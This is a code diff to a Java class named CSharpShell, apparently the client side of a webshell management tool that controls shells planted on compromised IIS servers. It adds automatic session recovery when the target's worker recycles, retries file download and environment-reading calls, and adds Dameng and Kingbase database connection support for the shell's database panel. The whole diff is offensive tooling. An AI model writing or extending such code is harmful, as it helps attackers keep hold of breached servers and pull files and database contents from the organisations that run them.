@@ -129,6 +129,32 @@ public class CSharpShell extends AbstractPayload {
     }
 
     public byte[] evalFunc(String className, String funcName, ReqParameter parameter) {
+        byte[] result = evalFuncOnce(className, funcName, parameter);
+        if (result == null && this.sessionId != null && funcName != null
+                && !"test".equalsIgnoreCase(funcName.trim())) {
+            // 目标端静态 sessionTable 丢了（IIS 回收 / 换 worker）时，payload 对带旧
+            // sessionId 的非 test 请求直接 return，表现为空响应。补一次 test：它既能
+            // 刷新 sessionId，也能确认通道活着；读类方法顺手重试一次，副作用方法只刷新会话。
+            try {
+                if (this.test() && isIdempotentFunction(funcName)) {
+                    result = evalFuncOnce(className, funcName, parameter);
+                }
+            } catch (Throwable t) {
+                Log.error(t);
+            }
+        }
+        return result;
+    }
+
+    /** 这些方法重放不会产生副作用，可以在刷新会话后直接重试。 */
+    private static boolean isIdempotentFunction(String funcName) {
+        String n = funcName.trim().toLowerCase();
+        return "getbasicsinfo".equals(n) || "getfile".equals(n) || "getfilesize".equals(n)
+                || "bigfiledownload".equals(n) || "bigfileupload".equals(n)
+                || "include".equals(n) || "getenvs".equals(n) || "getosinfo".equals(n);
+    }
+
+    private byte[] evalFuncOnce(String className, String funcName, ReqParameter parameter) {
         if (this.access > 0 && !this.isAlive) {
             return ApplicationContext.NULL_BYTES;
         } else {
@@ -416,6 +442,14 @@ public class CSharpShell extends AbstractPayload {
             case "mysql":
                 connectString = "server={databaseHost};port={databasePort};uid={databaseUserName};pwd={databasePassWord};database={currentDatabase};";
                 break;
+            case "dm":
+                // 达梦 DmProvider 官方格式: Server=host;Port=port;User Id=..;Password=..;Database=..  (默认端口 5236)
+                connectString = "Server={databaseHost};Port={databasePort};User Id={databaseUserName};Password={databasePassWord};Database={currentDatabase};";
+                break;
+            case "kingbase":
+                // 金仓 KdbndpProvider (兼容 Npgsql) 格式: Host=..;Port=..;Username=..;Password=..;Database=..  (默认端口 54321)
+                connectString = "Host={databaseHost};Port={databasePort};Username={databaseUserName};Password={databasePassWord};Database={currentDatabase};";
+                break;
             case "oracle":
                 String serviceType = dbInfo.isOracleIsSid() ? "SID" : "SERVICE_NAME";
                 connectString = "User ID={databaseUserName};Password={databasePassWord};Data Source=(DESCRIPTION = (ADDRESS_LIST= (ADDRESS = (PROTOCOL = TCP)(HOST = {databaseHost})(PORT = {databasePort}))) (CONNECT_DATA = ({SERVICE_TYPE} = {SERVICE_NAME_STR})));";
@@ -435,7 +469,15 @@ public class CSharpShell extends AbstractPayload {
                 connectString = "Host={databaseHost};Port={databasePort};Username={databaseUserName};Password={databasePassWord};Database={currentDatabase};";
         }
 
-        connectString = connectString.replace("{databaseHost}", dbInfo.getHost()).replace("{databasePort}", String.valueOf(dbInfo.getPort())).replace("{databaseCharset}", dbInfo.getDatabaseCharset2().getCharsetString()).replace("{currentDatabase}", currentDatabase).replace("{databaseUserName}", dbInfo.getUsername()).replace("{databasePassWord}", dbInfo.getPassword());
+        // 达梦/金仓不在「新建连接」对话框的硬编码端口表里(jar-only), 端口留空时按类型补默认值
+        int port = dbInfo.getPort();
+        String t = dbInfo.getDatabaseType() == null ? "" : dbInfo.getDatabaseType().toLowerCase();
+        if (port <= 0 || port == 3306) {
+            // 3306 是 DbInfo 构造默认值: 类型是达梦/金仓却还是 3306, 视为用户未改端口框
+            if ("dm".equals(t)) port = 5236;
+            else if ("kingbase".equals(t)) port = 54321;
+        }
+        connectString = connectString.replace("{databaseHost}", dbInfo.getHost()).replace("{databasePort}", String.valueOf(port)).replace("{databaseCharset}", dbInfo.getDatabaseCharset2().getCharsetString()).replace("{currentDatabase}", currentDatabase).replace("{databaseUserName}", dbInfo.getUsername()).replace("{databasePassWord}", dbInfo.getPassword());
         return connectString;
     }
 
@@ -584,17 +626,25 @@ public class CSharpShell extends AbstractPayload {
         LinkedList<String> postgresqlDrives = new LinkedList();
         LinkedList<String> sqliteDrives = new LinkedList();
         LinkedList<String> customDrives = new LinkedList();
+        // 2026-11-27: 达梦/金仓此前只加在 Java 载荷, C# 载荷漏了 → C# shell 的数据库面板看不到这两种类型
+        LinkedList<String> dmDrives = new LinkedList();
+        LinkedList<String> kingbaseDrives = new LinkedList();
         ALL_DATABASE_TYPE.put("mysql", mysqlDrives);
         ALL_DATABASE_TYPE.put("oracle", oracleDrives);
         ALL_DATABASE_TYPE.put("sqlserver", sqlserverDrives);
         ALL_DATABASE_TYPE.put("postgresql", postgresqlDrives);
         ALL_DATABASE_TYPE.put("sqlite", sqliteDrives);
+        ALL_DATABASE_TYPE.put("dm", dmDrives);
+        ALL_DATABASE_TYPE.put("kingbase", kingbaseDrives);
         ALL_DATABASE_TYPE.put("custom", customDrives);
         mysqlDrives.add("MySql.Data.MySqlClient.MySqlConnection");
         oracleDrives.add("Oracle.ManagedDataAccess.Client.OracleConnection");
         sqlserverDrives.add("System.Data.SqlClient.SqlConnection");
         postgresqlDrives.add("Npgsql.NpgsqlConnection");
         sqliteDrives.add("org.sqlite.JDBC");
+        // 达梦 DmProvider / 金仓 KdbndpProvider 的 ADO.NET 连接类 (需目标 bin 下有对应 dll; 见 getDatabaseConnectString)
+        dmDrives.add("Dm.DmConnection");
+        kingbaseDrives.add("Kdbndp.KdbndpConnection");
         customDrives.add("my.sql.Driver");
     }
 }
